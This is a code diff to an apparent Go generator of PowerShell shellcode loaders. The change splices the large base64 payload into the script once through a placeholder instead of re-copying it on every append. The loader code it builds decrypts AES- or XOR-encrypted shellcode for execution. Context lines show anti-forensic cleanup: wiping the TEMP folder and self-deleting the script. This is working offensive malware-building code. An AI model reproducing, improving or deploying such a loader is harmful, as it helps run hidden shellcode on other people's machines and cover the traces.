@@ -479,6 +479,13 @@ if ($hwnd -ne [IntPtr]::Zero) {
 		return "", fmt.Errorf("invalid base64 shellcode: %w", err)
 	}
 
+	// The encoded payload can be tens of megabytes. Appending it inline would
+	// force every later `script += ...` to re-copy the entire buffer, so keep
+	// a short placeholder in the script and splice the real payload in once,
+	// after all other assembly is done.
+	const payloadPlaceholder = "\x00LOADERPS_SHELLCODE_PAYLOAD\x00"
+	var encodedPayload string
+
 	if opts.Encrypt && opts.EncryptType != "" {
 		if opts.EncryptType == "AES" {
 			ciphertext, iv, err := AESEncrypt(shellcodeBytes, opts.AESKey)
@@ -487,7 +494,7 @@ if ($hwnd -ne [IntPtr]::Zero) {
 			}
 
 			encryptedData := append(iv, ciphertext...)
-			encodedEncrypted := base64.StdEncoding.EncodeToString(encryptedData)
+			encodedPayload = base64.StdEncoding.EncodeToString(encryptedData)
 
 			script += fmt.Sprintf(`
 # AES Decryption Function
@@ -539,11 +546,11 @@ function Decrypt-AES {
 $key = '%s'
 $encryptedShellcode = '%s'
 $shellcode = Decrypt-AES $encryptedShellcode $key
-`, psQuote(opts.AESKey), encodedEncrypted)
+`, psQuote(opts.AESKey), payloadPlaceholder)
 
 		} else if opts.EncryptType == "XOR" {
 			xorEncrypted := XOREncrypt(shellcodeBytes, opts.XORKey)
-			encodedXOR := base64.StdEncoding.EncodeToString(xorEncrypted)
+			encodedPayload = base64.StdEncoding.EncodeToString(xorEncrypted)
 
 			script += fmt.Sprintf(`
 # XOR Decryption Function
@@ -574,11 +581,11 @@ function Decrypt-XOR {
 $xorKey = '%s'
 $xorEncryptedShellcode = '%s'
 $shellcode = Decrypt-XOR $xorEncryptedShellcode $xorKey
-`, psQuote(opts.XORKey), encodedXOR)
+`, psQuote(opts.XORKey), payloadPlaceholder)
 		}
 	} else {
-		encodedShellcode := base64.StdEncoding.EncodeToString(shellcodeBytes)
-		script += `$shellcode = [System.Convert]::FromBase64String('` + encodedShellcode + `')
+		encodedPayload = base64.StdEncoding.EncodeToString(shellcodeBytes)
+		script += `$shellcode = [System.Convert]::FromBase64String('` + payloadPlaceholder + `')
 Write-Host "[+] Loaded $($shellcode.Length) bytes of shellcode"
 `
 	}
@@ -1001,6 +1008,12 @@ Remove-Item $env:TMP\* -Recurse -Force -ErrorAction SilentlyContinue
 $me = $MyInvocation.MyCommand.Path; if ($me) { Start-Sleep 2; Remove-Item $me -Force -ErrorAction SilentlyContinue }
 `
 		}
+	}
+
+	// Splice in the (potentially huge) base64 payload exactly once, after all
+	// other assembly, so the many small appends above never re-copy it.
+	if encodedPayload != "" {
+		script = strings.Replace(script, payloadPlaceholder, encodedPayload, 1)
 	}
 
 	script = stripPSComments(script)
